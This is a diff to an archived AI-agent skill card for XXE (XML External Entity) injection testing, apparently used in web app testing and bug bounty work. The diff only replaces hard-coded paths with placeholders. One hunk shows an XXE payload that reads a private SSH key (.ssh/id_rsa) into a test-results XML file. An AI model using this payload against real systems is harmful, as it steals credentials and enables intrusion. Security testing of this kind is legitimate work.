@@ -1,11 +1,11 @@
-<!-- archived from /root/.hermes/skills/security/offensive-xxe/SKILL.md on 2026-10-21 -->
+<!-- archived from <DSH_HOME>/skills/security/offensive-xxe/SKILL.md on 2026-10-21 -->
 
 ---
 name: offensive-xxe
 description: "XML External Entity injection testing checklist: classic XXE, blind XXE (out-of-band), XXE via file upload (SVG/docx), XXE in SOAP/REST, error-based XXE, XInclude attacks, and XXE filter bypass. Use for web app XXE testing and bug bounty."
 ---
 
-> 归档卡：原目录 `/root/.hermes/skills/security/offensive-xxe`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-xxe/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-xxe`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-xxe/…')`，不要相对 `references/legacy/` 解析。
 
 # SKILL: XML External Entity (XXE) Injection
 
@@ -462,7 +462,7 @@ test:
   with:
     xml-file: |
       <?xml version="1.0"?>
-      <!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///home/runner/.ssh/id_rsa">]>
+      <!DOCTYPE root [<!ENTITY xxe SYSTEM "file://<WORKDIR>/.ssh/id_rsa">]>
       <testsuites>&xxe;</testsuites>
 ```
 
